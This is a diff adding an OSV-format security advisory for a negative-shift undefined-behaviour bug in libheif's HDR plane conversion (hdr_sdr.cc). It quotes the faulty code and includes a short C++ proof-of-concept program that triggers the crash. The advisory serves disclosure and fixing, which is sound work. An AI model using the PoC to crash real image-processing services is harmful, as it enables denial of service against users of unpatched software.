@@ -1,0 +1,63 @@
+{
+  "modified": "2026-09-01T23:29:01Z",
+  "published": "2026-09-01T23:29:01Z",
+  "schema_version": "1.5.0",
+  "id": "GHSA-8857-r8x5-7499",
+  "details": "### Summary\r\nThis is a typical UB (Undefined Behavior) class vulnerability, falling under CWE-758 (Reliance on Undefined, Unspecified, or Implementation-Defined Behavior). Although it does not directly enable RCE like buffer overflow, the C/C++ standard explicitly states: the right operand of a shift operator (number of bits to shift) must be non-negative and strictly less than the bit width of the left operand. For `uint32_t x; x \u003e\u003e n;`, n must satisfy 0 ≤ n \u003c 32; otherwise, the behavior is undefined (the compiler may generate arbitrary code, not guaranteeing a crash, or even optimize it away, leading to security issues).  When `output_bits \u003e 16`, `shift2` becomes negative, and shifting by a negative number is undefined behavior in C/C++. For `output_bpp=20`, `shift1=12`, `shift2=-4`. With `output_bits=20` (20-bit output) and `input_bits=8`:  - `shift1 = 20 - 8 = 12` // Valid, 12 \u003c 32  - `shift2 = 8 - 12 = -4` // Negative shift! UB!  In `in \u003e\u003e shift2 → in \u003e\u003e -4`, this constitutes undefined behavior in the C standard. The UBSan output in the PoC precisely points this out:  ```hdr_sdr.cc:97:72: runtime error: shift exponent -4 is negative```\r\n\r\n### Details\r\n output_bits = 20（20-bit output)、input_bits = 8 ：\r\nshift1 = 20 - 8 = 12     // 12 \u003c 32\r\nshift2 = 8 - 12 = -4     // UB！\r\nin \u003e\u003e shift2  →  in \u003e\u003e -4  // this is UB\r\nPoC points:\r\nhdr_sdr.cc:97:72: runtime error: shift exponent -4 is negative\r\n\r\nlibheif/color-conversion/hdr_sdr.cc:97\r\nlibheif/color-conversion/hdr_sdr.cc:82-97:\r\nint input_bits = input-\u003eget_bits_per_pixel(channel);   \r\nint output_bits = target_state.bits_per_pixel;          \r\nint shift1 = output_bits - input_bits;  \r\nint shift2 = 8 - shift1;                \r\nfor each pixel:\r\n    int in = p_in[y * stride_in + x];\r\n    p_out[y * stride_out + x] = (uint16_t) ((in \u003c\u003c shift1) | (in \u003e\u003e shift2));\r\n\r\n### PoC\r\n// PoC #11: Op_to_hdr_planes negative shift UB (hdr_sdr.cc:97)\r\n// When output_bits \u003e 16, shift2 = 8 - shift1 becomes negative\r\n// e.g. input_bits=8, output_bits=24 =\u003e shift1=16, shift2=8-16=-8\r\n\r\n#include \"pixelimage.h\"\r\n#include \"color-conversion/colorconversion.h\"\r\n#include \u003cstdio.h\u003e\r\n#include \u003cstdlib.h\u003e\r\n#include \u003cstring.h\u003e\r\n#include \u003cstdint.h\u003e\r\n#include \u003cmemory\u003e\r\n\r\nint main() {\r\n    printf(\"=== PoC #11: Op_to_hdr_planes negative shift UB ===\\n\\n\");\r\n\r\n    int w = 16, h = 16;\r\n    auto img = std::make_shared\u003cHeifPixelImage\u003e();\r\n    img-\u003ecreate(w, h, heif_colorspace_YCbCr, heif_chroma_444);\r\n    img-\u003eadd_plane(heif_channel_Y, w, h, 8);\r\n    img-\u003eadd_plane(heif_channel_Cb, w, h, 8);\r\n    img-\u003eadd_plane(heif_channel_Cr, w, h, 8);\r\n    int stride;\r\n    uint8_t* p;\r\n    p = img-\u003eget_plane(heif_channel_Y, \u0026stride); memset(p, 128, (size_t)h*stride);\r\n    p = img-\u003eget_plane(heif_channel_Cb, \u0026stride); memset(p, 128, (size_t)h*stride);\r\n    p = img-\u003eget_plane(heif_channel_Cr, \u0026stride); memset(p, 128, (size_t)h*stride);\r\n\r\n    // output_bpp=24 =\u003e shift1=24-8=16, shift2=8-16=-8 =\u003e undefined behavior: negative shift\r\n    for (int out_bpp : {20, 24, 32}) {\r\n        printf(\"[Test] output_bpp=%d...\", out_bpp); fflush(stdout);\r\n        heif_color_conversion_options opts{};\r\n        opts.version = 1;\r\n        auto out = convert_colorspace(img, heif_colorspace_YCbCr, heif_chroma_444, nullptr, out_bpp, opts);\r\n        printf(\" returned %s\\n\", out ? \"non-null\" : \"nullptr\");\r\n        fflush(stdout);\r\n    }\r\n\r\n    printf(\"\\n=== Test Complete (look for UBSan 'shift exponent' message above) ===\\n\");\r\n    return 0;\r\n}\r\n\r\n\r\n### Impact\r\ncrash\r\n\r\n",
+  "affected": [
+    {
+      "package": {
+        "ecosystem": "DHI",
+        "name": "imagemagick",
+        "purl": "pkg:dhi/imagemagick"
+      },
+      "ranges": [
+        {
+          "type": "SEMVER",
+          "events": [
+            {
+              "introduced": "1.17.0"
+            },
+            {
+              "fixed": "1.23.3"
+            }
+          ]
+        }
+      ],
+      "database_specific": {
+        "source_ecosystem": "",
+        "source_package": "libheif 1.17.0"
+      }
+    },
+    {
+      "package": {
+        "ecosystem": "dhi",
+        "name": "libheif",
+        "purl": "pkg:dhi/libheif"
+      },
+      "ranges": [
+        {
+          "type": "SEMVER",
+          "events": [
+            {
+              "introduced": "1.17.0"
+            },
+            {
+              "fixed": "1.23.3"
+            }
+          ]
+        }
+      ],
+      "database_specific": {
+        "source_ecosystem": "",
+        "source_package": "libheif 1.17.0"
+      }
+    }
+  ],
+  "references": [
+    {
+      "type": "WEB",
+      "url": "https://github.com/strukturag/libheif/security/advisories/GHSA-8857-r8x5-7499"
+    }
+  ]
+}
